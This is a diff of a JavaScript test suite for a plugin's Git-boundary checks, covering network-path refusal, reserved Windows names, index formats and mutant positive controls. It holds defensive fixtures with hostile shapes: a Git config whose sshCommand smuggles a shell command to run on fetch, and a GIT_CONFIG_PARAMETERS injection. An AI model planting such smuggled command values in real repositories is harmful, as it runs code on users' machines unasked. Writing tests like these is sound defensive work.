@@ -1,6 +1,7 @@
 import assert from 'node:assert/strict'
 import { execFileSync, spawnSync } from 'node:child_process'
-import { appendFileSync, copyFileSync, cpSync, existsSync, linkSync, mkdirSync, readFileSync, readdirSync, rmSync, symlinkSync, writeFileSync } from 'node:fs'
+import { createHash } from 'node:crypto'
+import { appendFileSync,copyFileSync, cpSync, existsSync, linkSync, mkdirSync, readFileSync, readdirSync, renameSync, rmSync, symlinkSync, unlinkSync, writeFileSync } from 'node:fs'
 import { dirname, join, relative, resolve } from 'node:path'
 import { isDeepStrictEqual } from 'node:util'
 import { repo, sandbox } from '../wave0/sandbox.mjs'
@@ -19,8 +20,11 @@ const raw = '\uFEFF# ログイン\r\n[リンク](https://fixture.invalid/secret)
 const html = '<script>throw Error("private fixture")</script><p>試験</p>\n'
 const work = folder + '/progress.md'
 const progress = '# 進捗\n- 状態　進行中\n'
+// The plugin makes a Git directory for each question in the temporary folder, which is this one here.
+const temp = join(home, 'temp')
+mkdirSync(temp)
 const env = { PATH: process.env.PATH, SystemRoot: process.env.SystemRoot, HOME: home, USERPROFILE: home,
-  LANG: 'C.UTF-8', GIT_CONFIG_NOSYSTEM: '1' }
+  TEMP: temp, TMP: temp, TMPDIR: temp, LANG: 'C.UTF-8', GIT_CONFIG_NOSYSTEM: '1' }
 const options = { cwd: root, env, encoding: 'utf8', windowsHide: true }
 const git = (...args) => execFileSync('git', ['-c', 'core.hooksPath=disabled', ...args], options).trim()
 function put(file, text) {
@@ -60,15 +64,20 @@ block(globalThis, ['fetch', 'WebSocket', 'EventSource'], 'global')
 require('node:module').syncBuiltinESMExports()
 `)
 const guarded = (...args) => spawnSync(process.execPath, ['--require', offline, ...args], options)
-function run(action, { args = [], fail, target = root, id = task, name = screen, tool = script } = {}) {
-  const result = guarded(tool, action, '--root', target, '--task', id, '--screen', name, ...args)
+function run(action, { args = [], fail, target = root, id = task, name = screen, tool = script, extra } = {}) {
+  // Inline values, so an ID that starts with a dash reaches the script as an ID.
+  const argv = [tool, action, '--root', target, '--task=' + id, '--screen=' + name, ...args]
+  const result = extra ? spawnSync(process.execPath, ['--require', offline, ...argv], { ...options, env: { ...env, ...extra } }) :
+    guarded(...argv)
   assert.equal(result.status, fail ? 1 : 0, result.stderr)
   assert.doesNotMatch(result.stderr, /network blocked/)
   assert.doesNotMatch(result.stdout + result.stderr, /private fixture|fixture\.invalid|ログイン/)
   if (fail) {
     assert.equal(result.stdout, '')
     assert.match(result.stderr, fail)
-  } else return JSON.parse(result.stdout)
+    return result.stderr
+  }
+  return JSON.parse(result.stdout)
 }
 const inspect = args => run('status', { args })
 const apply = sha => ['--apply', '--expect', sha, '--expect-progress', first.progressSha256]
@@ -82,11 +91,482 @@ run('status', { fail: /Git/ })
 put('.gitignore', '/.agent/.local/\n')
 run('status', { target: dir, fail: /Missing task/ })
 run('status', { id: '../outside', fail: /task/ })
-for (const name of ['../secret', 'C:/other', '_tokens', 'con', 'NUL', 'prn', 'aux', 'Com0', 'com1', 'LPT9',
-  'COM\u00b9', 'COM\u00b2', 'lpt\u00b3', 'x.html', 'file:stream']) {
-  run('snapshot', { name, fail: /Invalid screen ID/ })
+// The same table is checked against capture.py of mock-capture.
+const ids = JSON.parse(readFileSync(join(repo, 'tests/extra/design-ids.json'), 'utf8'))
+for (const id of ids.tasks.refused) run('status', { id, fail: /Invalid task ID/ })
+for (const id of ids.tasks.accepted.filter(id => id !== task)) run('status', { id, fail: /Missing task progress/ })
+for (const name of ids.screens.refused) run('snapshot', { name, fail: /Invalid screen ID/ })
+for (const name of ids.screens.accepted) assert.equal(run('status', { name }).files.spec.state, 'missing')
+// Git says whether .agent/.local/ is ignored and untracked without reading the project's Git settings or objects:
+// it gets a Git directory made for the question, with the project's index and info/exclude.
+const dotGit = join(root, '.git')
+const config = readFileSync(join(dotGit, 'config'), 'utf8')
+function configured(setting, use) {
+  writeFileSync(join(dotGit, 'config'), config + setting + '\n')
+  try { use() } finally { writeFileSync(join(dotGit, 'config'), config) }
 }
-for (const name of ['com10', 'console', 'nul_1']) assert.equal(run('status', { name }).files.spec.state, 'missing')
+// A project with the task and documents of these tests at another Git root.
+function prepare(target) {
+  for (const [file, text] of [[work, progress], ['.gitignore', '/.agent/.local/\n'], [spec, raw], [mock, html]]) {
+    mkdirSync(join(target, file, '..'), { recursive: true })
+    writeFileSync(join(target, file), text)
+  }
+}
+const win = process.platform === 'win32'
+const forward = path => path.replaceAll('\\', '/')
+const at = (target, ...args) => git('-c', 'user.name=test', '-c', 'user.email=test@example.invalid', '-C', target, ...args)
+// A project with one commit of the given files, data under .agent/.local/ included, and then the task.
+function repository(name, files, ...init) {
+  const target = join(home, name)
+  git('init', '-q', ...init, target)
+  const all = { '.gitignore': '/.agent/.local/\n', ...files }
+  for (const [file, text] of Object.entries(all)) {
+    mkdirSync(dirname(join(target, file)), { recursive: true })
+    writeFileSync(join(target, file), text)
+  }
+  at(target, 'add', '-f', '--', ...Object.keys(all))
+  at(target, 'commit', '-q', '-m', 'fixture')
+  prepare(target)
+  return target
+}
+// The two scripts with lines of git-boundary.mjs changed, for positive controls.
+function mutant(name, edits, base = join(home, 'mutants')) {
+  const folder = join(base, name)
+  mkdirSync(folder, { recursive: true })
+  copyFileSync(script, join(folder, 'local-design.mjs'))
+  let source = readFileSync(join(plugin, 'references/scripts/git-boundary.mjs'), 'utf8')
+  for (const [from, to] of edits) {
+    assert.ok(source.includes(from), name + ' lacks ' + from)
+    source = source.replace(from, () => to)
+  }
+  writeFileSync(join(folder, 'git-boundary.mjs'), source)
+  return join(folder, 'local-design.mjs')
+}
+// An index of version 2 with its entries in the given order. Git does not sort an index that it reads.
+function writeIndex(target, names) {
+  const blob = Buffer.from(at(target, 'hash-object', '-w', '.gitignore'), 'hex')
+  const entries = names.map(name => {
+    const fixed = Buffer.alloc(62)
+    fixed.writeUInt32BE(0o100644, 24)
+    blob.copy(fixed, 40)
+    fixed.writeUInt16BE(Buffer.byteLength(name), 60)
+    const entry = Buffer.concat([fixed, Buffer.from(name)])
+    return Buffer.concat([entry, Buffer.alloc(8 - entry.length % 8)])
+  })
+  const header = Buffer.alloc(12)
+  header.write('DIRC')
+  header.writeUInt32BE(2, 4)
+  header.writeUInt32BE(names.length, 8)
+  const content = Buffer.concat([header, ...entries])
+  writeFileSync(join(target, '.git/index'), Buffer.concat([content, createHash('sha1').update(content).digest()]))
+}
+// CI has a current Git, so there these have to run rather than be skipped.
+function required(ran, what) {
+  if (ran) return true
+  assert.ok(!process.env.CI, 'CI has to run the ' + what)
+  console.log('SKIP ' + what + ': this Git cannot set it up')
+  return false
+}
+// An empty .git is not a Git directory, so the root is no repository, whatever else lies in it.
+const bareRoot = join(home, 'bare root')
+prepare(bareRoot)
+for (const name of ['.git', 'objects', 'refs']) mkdirSync(join(bareRoot, name))
+writeFileSync(join(bareRoot, 'HEAD'), 'ref: refs/heads/main\n')
+writeFileSync(join(bareRoot, 'config'),
+  '[core]\n\trepositoryformatversion = 0\n\tbare = false\n\tworktree = .\n[include]\n\tpath = ../extra\n')
+// A second copy of the Git directory, which a commondir file makes the common Git directory.
+const shared = join(home, 'common')
+cpSync(dotGit, shared, { recursive: true })
+const commondir = join(dotGit, 'commondir')
+{
+  // Real worktrees, submodules and separate Git directories are accepted: .git names a folder elsewhere.
+  const origin = join(home, 'origin')
+  git('init', '-q', origin)
+  writeFileSync(join(origin, '.gitignore'), '/.agent/.local/\n')
+  at(origin, 'add', '.gitignore')
+  at(origin, 'commit', '-q', '-m', 'fixture')
+  const tree = join(home, '作業ツリー')
+  at(origin, 'worktree', 'add', '-q', tree)
+  const apart = join(home, 'apart')
+  git('init', '-q', '--separate-git-dir', join(home, 'apart.git'), apart)
+  const parent = join(home, 'parent')
+  git('init', '-q', parent)
+  at(parent, '-c', 'protocol.file.allow=always', 'submodule', 'add', '-q', origin, 'sub')
+  for (const target of [tree, apart, join(parent, 'sub')]) {
+    assert.match(readFileSync(join(target, '.git'), 'utf8'), /^gitdir: /)
+    prepare(target)
+    assert.equal(run('snapshot', { target }).preview, true, target)
+  }
+  // A rule in info/exclude alone counts, for a worktree the one of the common directory. So does a detached HEAD.
+  writeFileSync(join(tree, '.gitignore'), '# none\n')
+  writeFileSync(join(origin, '.git/info/exclude'), '/.agent/.local/\n')
+  assert.equal(run('snapshot', { target: tree }).preview, true)
+  at(apart, 'commit', '-q', '--allow-empty', '-m', 'fixture')
+  at(apart, 'checkout', '-q', '--detach')
+  assert.match(readFileSync(join(home, 'apart.git/HEAD'), 'utf8'), /^[0-9a-f]{40}\n$/)
+  assert.equal(run('snapshot', { target: apart }).preview, true)
+  const excluded = repository('excluded', {})
+  writeFileSync(join(excluded, '.gitignore'), '# none\n')
+  writeFileSync(join(excluded, '.git/info/exclude'), '/.agent/.local/\n')
+  assert.equal(run('snapshot', { target: excluded }).preview, true)
+  run('snapshot', { target: excluded, fail: /not ignored by Git/,
+    tool: mutant('no exclude', [["if (exclude) writeFileSync(join(gitdir, 'info/exclude'), exclude)", '']]) })
+}
+// Git reads none of the settings of the project, so none is refused: includes of a broken file or of a device
+// path, and values that would name programs, another work tree or other machines. Each names something that does
+// not exist on this machine, so a query that read them could not reach out.
+const malformed = join(home, 'broken config')
+writeFileSync(malformed, '[core\n')
+for (const setting of ['[core]\n\texcludesfile = ' + forward(join(home, 'ignore')),
+  '[core]\n\texcludesfile = ~/ignore # //a comment', '[core]\n\texcludesfile = %(prefix)/share/ignore',
+  '[core]\n\texcludesfile = tools/ignore', '[include]\n\tpath = ' + forward(malformed),
+  '[includeIf "gitdir:x"]\n\tpath = //./design-bridge-none/extra', '[core] [include] path=//./design-bridge-none/extra',
+  '[core]\n\texcludesfile = //./design-bridge-none/ignore', '[core]\n\tworktree = //./design-bridge-none/tree',
+  '[core]\n\tattributesfile = //./design-bridge-none/attributes', '[core]\n\thooksPath = //./design-bridge-none/hooks',
+  '[core]\n\tfsmonitor = //./design-bridge-none/monitor', '[core']) {
+  configured(setting, () => run('status'))
+}
+configured('# ' + 'x'.repeat(1024 * 1024), () => run('status', { fail: /config of the Git directory must be a plain file of at most 1 MiB/ }))
+configured('[extensions]\n\tobjectformat = sha256', () => {
+  run('status', { fail: /SHA-256/ })
+  run('status', { tool: mutant('no format check', [["!objectFormat.test(readFileSync(config, 'latin1'))", 'true']]) })
+})
+configured('[extensions]\n\tcompatObjectFormat = sha256', () => run('status'))
+// A plain sha1 is the default format. Any other value is refused, and so is a continued line or a stray quote.
+for (const setting of ['[extensions]\n\tobjectformat = sha1', '[extensions]\r\n\tobjectFormat="sha1" # note\r',
+  '[extensions] objectformat=sha1', '# objectformat in a comment']) {
+  configured(setting, () => run('status'))
+}
+for (const setting of ['[extensions]\n\tobjectformat = sha1256', '[extensions]\n\tobjectformat = sha1\\\n256',
+  '[extensions]\n\tobjectformat = "sha', '[extensions]\n\tobjectformat =']) {
+  configured(setting, () => run('status', { fail: /object format other than sha1/ }))
+}
+configured('[extensions]\n\tobjectformat = sha1', () => run('status', { fail: /SHA-256/, tool: mutant('any format name',
+  [[String.raw`const objectFormat = /(?<!compat)objectformat\s*=(?![ \t]*(?:sha1|"sha1")[ \t]*(?:[#;][^\n]*)?(?:\r?\n|$))/i`,
+    'const objectFormat = /(?<!compat)objectformat/i']]) }))
+writeFileSync(join(dotGit, 'config.worktree'), '[include]\n\tpath = ' + forward(malformed) + '\n')
+run('status')
+rmSync(join(dotGit, 'config.worktree'))
+{
+  // A rule that only the project's settings name does not count, although the project's own git follows it.
+  const list = join(home, 'ignore list')
+  writeFileSync(list, '/.agent/.local/\n')
+  const included = join(home, 'included')
+  writeFileSync(included, '[core]\n\texcludesfile = ' + forward(list) + '\n')
+  put('.gitignore', '# none\n')
+  for (const setting of ['[core]\n\texcludesfile = ' + forward(list), '[include]\n\tpath = ' + forward(included)]) {
+    configured(setting, () => {
+      assert.equal(git('check-ignore', '--no-index', '--', '.agent/.local/'), '.agent/.local/')
+      run('status', { fail: /not ignored by Git/ })
+    })
+  }
+  // Nor do the user's own ignore files: the project's settings can replace core.excludesFile, and then the user's
+  // own git no longer ignores the folder.
+  const empty = join(home, 'empty list')
+  writeFileSync(empty, '')
+  const global = join(home, '.gitconfig')
+  writeFileSync(global, '[core]\n\texcludesfile = ' + forward(list) + '\n')
+  try {
+    assert.equal(git('check-ignore', '--no-index', '--', '.agent/.local/'), '.agent/.local/')
+    run('status', { fail: /not ignored by Git/ })
+    configured('[core]\n\texcludesfile = ' + forward(empty), () => {
+      assert.equal(spawnSync('git', ['check-ignore', '-q', '--no-index', '--', '.agent/.local/'], options).status, 1)
+      run('status', { fail: /not ignored by Git/ })
+      run('status', { tool: mutant('user ignore file', [["'-c', 'core.excludesFile=/dev/null', ", '']]) })
+    })
+  } finally { rmSync(global) }
+  const standard = join(home, '.config/git/ignore')
+  mkdirSync(dirname(standard), { recursive: true })
+  writeFileSync(standard, '/.agent/.local/\n')
+  try {
+    assert.equal(git('check-ignore', '--no-index', '--', '.agent/.local/'), '.agent/.local/')
+    run('status', { fail: /not ignored by Git/ })
+  } finally { rmSync(standard) }
+  // A variable of the caller that would add a setting is not passed on.
+  const injected = { GIT_CONFIG_PARAMETERS: "'core.excludesfile=" + forward(list) + "'" }
+  assert.equal(execFileSync('git', ['check-ignore', '--no-index', '--', '.agent/.local/'],
+    { ...options, env: { ...env, ...injected } }).trim(), '.agent/.local/')
+  run('status', { extra: injected, fail: /not ignored by Git/ })
+  put('.gitignore', '/.agent/.local/\n')
+}
+// commondir moves the config, the objects and info/exclude to another folder. Git reads only info/exclude there.
+writeFileSync(commondir, '../../common\n')
+run('status')
+writeFileSync(join(shared, 'config'), config + '[include]\n\tpath = ' + forward(malformed) + '\n')
+run('status')
+writeFileSync(join(shared, 'config'), config + '[extensions]\n\tobjectformat = sha256\n')
+run('status', { fail: /SHA-256/ })
+writeFileSync(join(shared, 'config'), config)
+put('.gitignore', '# none\n')
+mkdirSync(join(shared, 'info'), { recursive: true })
+writeFileSync(join(shared, 'info/exclude'), '/.agent/.local/\n')
+run('status')
+put('.gitignore', '/.agent/.local/\n')
+// A pointer of 4096 bytes is read, and a longer one is refused.
+function pointer(file, prefix, target, size) {
+  const room = size - Buffer.byteLength(prefix + target + '\n')
+  writeFileSync(file, prefix + './'.repeat(room >> 1) + '/'.repeat(room & 1) + target + '\n')
+  assert.equal(readFileSync(file).length, size)
+}
+pointer(commondir, '', '../../common', 4096)
+run('status')
+pointer(commondir, '', '../../common', 4097)
+run('status', { fail: /commondir file/ })
+// Looking below /net or /Network connects to the host named there (POSIX; on Windows such a path lacks a drive).
+const unreachable = 'design-bridge.invalid/x'
+const mounts = ['/net/' + unreachable, '/Network/' + unreachable, '/./net/' + unreachable, '../'.repeat(30) + 'net/' + unreachable]
+for (const [value, reason] of [['//server/share/x', /network path/], ['\\\\server\\share\\x', /network path/],
+  ['../../missing', /not a real folder/], ['', /commondir file/],
+  ...(win ? [['\\x', /without its drive/], ['/x', /without its drive/], ['C:x', /without its drive/],
+    ['../../common.', /Windows reads differently/], ['../../common::$INDEX_ALLOCATION', /Windows reads differently/],
+    ['../../aux', /Windows reads differently/]] : mounts.map(value => [value, /network path/]))]) {
+  writeFileSync(commondir, value + '\n')
+  run('status', { fail: reason })
+}
+rmSync(commondir)
+{
+  // info/exclude is read whole for its copy, so it is at most 1 MiB.
+  const excluded = join(dotGit, 'info/exclude')
+  const before = existsSync(excluded) ? readFileSync(excluded) : undefined
+  mkdirSync(dirname(excluded), { recursive: true })
+  writeFileSync(excluded, Buffer.alloc(1024 * 1024, '#'))
+  run('status')
+  writeFileSync(excluded, Buffer.alloc(1024 * 1024 + 1, '#'))
+  run('status', { fail: /info\/exclude of the Git directory must be a plain file of at most 1 MiB/ })
+  if (before) writeFileSync(excluded, before)
+  else rmSync(excluded)
+}
+{
+  // A .git file may name the Git directory elsewhere. A network path in it is refused before it is touched.
+  const moved = join(home, 'moved git')
+  renameSync(dotGit, moved)
+  for (const target of [moved, '../moved git']) {
+    writeFileSync(dotGit, 'gitdir: ' + target + '\r\n')
+    run('status')
+  }
+  pointer(dotGit, 'gitdir: ', '../moved git', 4096)
+  run('status')
+  pointer(dotGit, 'gitdir: ', '../moved git', 4097)
+  run('status', { fail: /must hold one line/ })
+  for (const target of ['//server/share/x', '\\\\server\\share\\x', '//?/C:/x', '\\??\\UNC\\server\\share',
+    ...(win ? [] : mounts)]) {
+    writeFileSync(dotGit, 'gitdir: ' + target + '\n')
+    run('status', { fail: /network path/ })
+  }
+  // Without the check the path is looked at. Only where nothing is mounted at /net, so nothing is reached.
+  if (!win && !existsSync('/net')) {
+    writeFileSync(dotGit, 'gitdir: /net/' + unreachable + '\n')
+    run('status', { fail: /not a real folder/, tool: mutant('automount', [['check(!mount || mount === automount.exec(root)?.[0], network)', '']]) })
+  }
+  // Names that only look like reserved ones are read as written.
+  for (const name of win ? ['console', 'com10', 'auxiliary'] : ['moved git.']) {
+    renameSync(moved, join(home, name))
+    writeFileSync(dotGit, 'gitdir: ../' + name + '\n')
+    run('status')
+    renameSync(join(home, name), moved)
+  }
+  for (const content of ['gitdir:' + moved, 'gitdir: ' + moved + '\nmore', 'gitdir: \n', '']) {
+    writeFileSync(dotGit, content)
+    run('status', { fail: /must hold one line/ })
+  }
+  // Windows drops a trailing dot or space, opens a stream after a colon and takes some names for devices, so git
+  // would open something other than what was checked. No drive is named for \x and C:x.
+  for (const [value, reason] of win ? [...['../moved git.', '../moved git ', '../dot./git', '../space /git', 'a/.../git',
+    '../moved git::$INDEX_ALLOCATION', '../moved git:stream', '../aux', '../con.d/git', '../NUL .git', '../com1',
+    '../LPT\u00b9', '../conin$'].map(value => [value, /Windows reads differently/]),
+  ...['\\x', '/x', 'C:x'].map(value => [value, /without its drive/])] : []) {
+    writeFileSync(dotGit, 'gitdir: ' + value + '\n')
+    run('status', { fail: reason })
+  }
+  writeFileSync(dotGit, 'gitdir: ../missing\n')
+  run('status', { fail: /not a real folder/ })
+  writeFileSync(dotGit, 'gitdir: ' + home + '\n')
+  run('status', { fail: /lacks HEAD, objects or refs/ })
+  rmSync(dotGit)
+  renameSync(moved, dotGit)
+}
+if (win) {
+  // The Git directory under a name with a trailing dot, whose index tracks a file of .agent/.local/: without the
+  // check git reads another index and misses it.
+  git('add', '-f', '--', work)
+  const dotted = join(home, 'dotted.')
+  renameSync(dotGit, dotted)
+  writeFileSync(dotGit, 'gitdir: ../dotted.\n')
+  try {
+    run('status', { fail: /Windows reads differently/ })
+    run('status', { tool: mutant('no name check',
+      [[String.raw`!windows || value.replace(/^[A-Za-z]:/, '').split(/[\\/]/).every(name => !name || sameName(name))`, 'true']]) })
+  } finally {
+    rmSync(dotGit)
+    renameSync(dotted, dotGit)
+  }
+  git('rm', '--cached', '-q', '--', work)
+}
+{
+  // HEAD, objects and refs make a Git directory; without one of them git would look elsewhere.
+  const headFile = join(dotGit, 'HEAD')
+  const headText = readFileSync(headFile, 'utf8')
+  for (const bad of ['garbage\n', 'ref: heads/main\n', 'a'.repeat(39) + '\n', '']) {
+    writeFileSync(headFile, bad)
+    run('status', { fail: /lacks HEAD, objects or refs/ })
+  }
+  writeFileSync(headFile, headText)
+  for (const name of ['objects', 'refs']) {
+    const aside = join(home, 'moved ' + name)
+    renameSync(join(dotGit, name), aside)
+    run('status', { fail: /lacks HEAD, objects or refs/ })
+    renameSync(aside, join(dotGit, name))
+  }
+}
+const plain = join(home, 'no repository')
+prepare(plain)
+run('status', { target: plain, fail: /not the root of a Git repository/ })
+run('status', { target: bareRoot, fail: /not the root of a Git repository \(its Git directory/ })
+{
+  // A sparse index keeps a directory as one entry, whose objects git reads to expand it. With the project's own
+  // Git directory that read reaches its alternates and, in a partial clone, runs what its settings name to fetch.
+  const sparse = repository('sparse', { 'd/a.txt': 'a\n', 'other/b.txt': 'b\n' })
+  const kept = readFileSync(join(sparse, '.git/config'), 'utf8')
+  const tree = at(sparse, 'rev-parse', 'HEAD:d')
+  let collapsed = false
+  try {
+    at(sparse, 'sparse-checkout', 'set', '--cone', '--sparse-index', 'other')
+    collapsed = at(sparse, 'ls-files', '--sparse').split('\n').includes('d/')
+  } catch {}
+  required(collapsed, 'sparse index checks')
+  // Only the index stays sparse: the settings and patterns of the sparse checkout go.
+  writeFileSync(join(sparse, '.git/config'), kept)
+  rmSync(join(sparse, '.git/config.worktree'), { force: true })
+  rmSync(join(sparse, '.git/info/sparse-checkout'), { force: true })
+  prepare(sparse)
+  const status = tool => guarded(tool, 'status', '--root', sparse, '--task=' + task, '--screen=' + screen)
+  const without = mutant('project git directory',
+    [["'--git-dir=' + gitdir,", "'--git-dir=' + join(root, '.git'),"], ["GIT_NO_LAZY_FETCH: '1', GIT_ALLOW_PROTOCOL: 'none'", '']])
+  const refused = () => run('status', { target: sparse, ...(collapsed ? { fail: /Git reported an error for the project: "error: / } : {}) })
+  const alternates = join(sparse, '.git/objects/info/alternates')
+  writeFileSync(alternates, forward(join(home, 'no such objects')) + '\n')
+  assert.doesNotMatch(JSON.stringify(refused()), /alternate/)
+  if (collapsed) assert.match(status(without).stderr, /alternate/)
+  rmSync(alternates)
+  rmSync(join(sparse, '.git/objects', tree.slice(0, 2), tree.slice(2)), { force: true })
+  const marker = join(home, 'fetch ran')
+  writeFileSync(join(sparse, '.git/config'), kept + '[core]\n\trepositoryformatversion = 1\n\tsshCommand = "echo ran >> \'' +
+    forward(marker) + '\' #"\n[extensions]\n\tpartialClone = origin\n[remote "origin"]\n\turl = ssh://127.0.0.1:9/x\n\tpromisor = true\n')
+  refused()
+  assert.ok(!existsSync(marker), 'what the project names to fetch ran')
+  if (collapsed) {
+    status(without)
+    assert.ok(existsSync(marker), 'the control did not run the fetch')
+  }
+  // A full index with files left out of the work tree is read as usual.
+  const skipping = repository('skipping', { 'd/a.txt': 'a\n', 'other/b.txt': 'b\n' })
+  at(skipping, 'sparse-checkout', 'set', '--cone', 'other')
+  prepare(skipping)
+  assert.equal(run('snapshot', { target: skipping }).preview, true)
+  // A tracked file of .agent/.local/ inside a directory kept as one entry drops out of the listing, with an error
+  // and exit 0: the error has to count.
+  const hidden = repository('hidden', { '.agent/.local/kept.txt': 'data\n', 'd/a.txt': 'a\n' })
+  let folded = false
+  try {
+    at(hidden, 'sparse-checkout', 'set', '--cone', '--sparse-index', 'd')
+    folded = at(hidden, 'ls-files', '--sparse').split('\n').includes('.agent/')
+  } catch {}
+  if (required(folded, 'check of a tracked file in a collapsed .agent/')) {
+    prepare(hidden)
+    run('status', { target: hidden, fail: /Git reported an error for the project: "error: / })
+    run('status', { target: hidden, tool: mutant('errors ignored',
+      [["const error = /^(?:error|fatal|BUG): .*/m.exec(result.stderr ?? '')?.[0]", 'const error = undefined']]) })
+  }
+  // A split index keeps its entries in a shared part, which git reads from beside the index.
+  for (const [name, files, fail] of [['split', { 'd/a.txt': 'a\n' }],
+    ['split tracked', { '.agent/.local/kept.txt': 'data\n' }, /Tracked local data/]]) {
+    const split = repository(name, files)
+    at(split, 'update-index', '--split-index')
+    assert.ok(readdirSync(join(split, '.git')).some(file => file.startsWith('sharedindex.')))
+    if (fail) run('status', { target: split, fail })
+    else assert.equal(run('snapshot', { target: split }).preview, true)
+  }
+  // Read as SHA-1, a SHA-256 index is garbage, which git may list without an error: the tracked file is missed.
+  let sha256 = false
+  try {
+    git('init', '-q', '--object-format=sha256', join(home, 'format probe'))
+    sha256 = true
+  } catch {}
+  if (required(sha256, 'SHA-256 repository check')) {
+    const long = repository('long hashes', { '.agent/.local/kept.txt': 'data\n' }, '--object-format=sha256')
+    run('status', { target: long, fail: /SHA-256/ })
+    const unchecked = mutant('any object format', [["!objectFormat.test(readFileSync(config, 'latin1'))", 'true']])
+    const read = guarded(unchecked, 'status', '--root', long, '--task=' + task, '--screen=' + screen)
+    // Without the check the project passes, although git tracks a file of .agent/.local/.
+    if (/Git reported an error/.test(read.stderr)) console.log('SKIP SHA-256 control: this Git reports an error for the other format')
+    else assert.equal(read.status, 0, read.stderr)
+  }
+  // The plugin inside the project: -C keeps the paths relative to the project. Without it the paths would be read
+  // below the plugin, where this rule ignores them and nothing is tracked.
+  const inside = repository('inside', { '.agent/.local/kept.txt': 'data\n' })
+  writeFileSync(join(inside, '.gitignore'), '.local/\n')
+  run('status', { target: inside, tool: mutant('in the project', [], join(inside, 'tools')), fail: /Tracked local data/ })
+  run('status', { target: inside, tool: mutant('without -C', [["'-C', root, ", '']], join(inside, 'tools')) })
+}
+{
+  // A file tracked as .Agent/.local/ lies in the folder that the plugin writes where names ignore case, and it
+  // counts on every system. Only the index spells it so here: the folder on disk is .agent.
+  const cased = repository('cased', {})
+  at(cased, 'update-index', '--add', '--cacheinfo', '100644,' + at(cased, 'rev-parse', 'HEAD:.gitignore') + ',.Agent/.local/x')
+  assert.ok(at(cased, 'ls-files').split('\n').includes('.Agent/.local/x'))
+  run('status', { target: cased, fail: /Tracked local data/ })
+  run('status', { target: cased, tool: mutant('by case', [["':(icase).agent')", "'.agent')"]]) })
+}
+{
+  // A file, a link or a submodule in place of .agent or .agent/.local lets Git replace the folder, so they count
+  // as much as anything below .agent/.local. The rest of .agent is the user's own.
+  const kinds = repository('kinds', {})
+  const blob = at(kinds, 'rev-parse', 'HEAD:.gitignore')
+  const track = (mode, path) => at(kinds, 'update-index', '--add', '--cacheinfo', mode + ',' + blob + ',' + path)
+  for (const [mode, path] of [['100644', '.agent'], ['120000', '.agent'], ['160000', '.AGENT'], ['100644', '.agent/.local'],
+    ['120000', '.agent/.local'], ['160000', '.Agent/.Local']]) {
+    track(mode, path)
+    run('status', { target: kinds, fail: /Tracked local data/ })
+    at(kinds, 'update-index', '--force-remove', '--', path)
+  }
+  track('100644', '.agent/skills/x')
+  track('100644', '.agent/.localfile')
+  run('status', { target: kinds })
+  // Without the filter of the listing everything of .agent would count.
+  run('status', { target: kinds, fail: /Tracked local data/,
+    tool: mutant('all of .agent', [['some(path => localData.test(path))', 'some(Boolean)']]) })
+  track('100644', '.agent/.local')
+  run('status', { target: kinds, tool: mutant('only below', [["':(icase).agent')", "':(icase).agent/.local/')"]]) })
+}
+{
+  // Git reads an index out of order without complaint, and a search below a prefix then passes over the data.
+  const unordered = repository('unordered', {})
+  writeIndex(unordered, ['z', 'zz', '.agent/.local/x'])
+  assert.equal(at(unordered, 'ls-files'), 'z\nzz\n.agent/.local/x')
+  run('status', { target: unordered, fail: /Tracked local data/ })
+  run('status', { target: unordered, tool: mutant('below a prefix', [["':(icase).agent')", "'.agent/.local/')"]]) })
+}
+{
+  // The project's settings decide whether its own git ignores case, so a rule has to count either way.
+  const ignoring = repository('ignoring', {})
+  for (const [rules, only] of [['/.AGENT/.LOCAL/\n', 'true'], ['/.agent/.local/\n!/.AGENT/.LOCAL/\n', 'false']]) {
+    writeFileSync(join(ignoring, '.gitignore'), rules)
+    run('status', { target: ignoring, fail: /not ignored by Git/ })
+    run('status', { target: ignoring, tool: mutant('ignorecase ' + only, [["['true', 'false']", "['" + only + "']"]]) })
+  }
+}
+{
+  // The Git directory of each question is removed, and one that cannot be does not replace the answer.
+  const made = () => readdirSync(temp).filter(name => name.startsWith('design-bridge-git-'))
+  assert.deepEqual(made(), [])
+  const removal = 'rmSync(gitdir, { recursive: true, force: true, maxRetries: 5, retryDelay: 200 })'
+  run('status', { tool: mutant('kept', [[removal, '']]) })
+  const failing = [removal, "throw Error('cannot remove')"]
+  run('status', { tool: mutant('removal fails', [failing]) })
+  run('status', { tool: mutant('removal counts', [failing, ['try { ', ''], [' } catch {}', '']]), fail: /Git could not be asked/ })
+  assert.equal(made().length, 3)
+  for (const name of made()) rmSync(join(temp, name), { recursive: true })
+}
 run('status', { args: ['--apply'], fail: /Only snapshot/ })
 run('snapshot', { args: ['--revision', '../outside'], fail: /revision/ })
 run('snapshot', { args: ['--root', root], fail: /Repeated/ })
@@ -171,10 +651,17 @@ run('status', { args: ['--revision', '3'], fail: /incomplete/ })
   const gits = win ? [['git.exe', options], ['git.com', options], ['bin/git.exe', relative]] : [['bin/git', relative]]
   // A plain call must find each placement, or the checks below could pass for the wrong reason.
   const naive = "require('node:child_process').execFileSync('git', ['--version'], { stdio: 'ignore' })"
+  const status = tool => [tool, 'status', '--root', root, '--task', task, '--screen', screen, ...v2]
   for (const [file, base] of gits) plant([file], fakeGit, () => {
     assert.notEqual(spawnSync(process.execPath, ['-e', naive], base).status, 0, file + ' was not found')
-    const r = spawnSync(process.execPath, [script, 'status', '--root', root, '--task', task, '--screen', screen, ...v2], base)
+    const r = spawnSync(process.execPath, status(script), base)
     assert.equal(r.status, 0, file + ': ' + r.stderr)
+  })
+  // A copy whose git starts in the project runs the program there, so the loop above covers it.
+  const started = mutant('query in the project', [['cwd: here,', 'cwd: root,']])
+  const [file, base] = gits.at(-1)
+  plant([file], fakeGit, () => {
+    assert.match(spawnSync(process.execPath, status(started), base).stderr, /Git reported an error/)
   })
 }
 if (process.argv.includes('--links')) {
@@ -188,6 +675,55 @@ if (process.argv.includes('--links')) {
   run('snapshot', { args: ['--revision', '4'], fail: /link/ })
   linkSync(join(root, spec), join(root, 'specs/screens/linked.md'))
   run('snapshot', { name: 'linked', fail: /regular file/ })
+  // A linked .git, config or info, and a Git directory reached through a link inside the project.
+  const moved = join(home, 'linked git')
+  renameSync(dotGit, moved)
+  symlinkSync(moved, dotGit, kind)
+  run('status', { fail: /not a link or junction/ })
+  unlinkSync(dotGit)
+  renameSync(moved, dotGit)
+  // A file link where this user may make one, otherwise a junction.
+  const copied = join(home, 'config copy')
+  writeFileSync(copied, config)
+  rmSync(join(dotGit, 'config'))
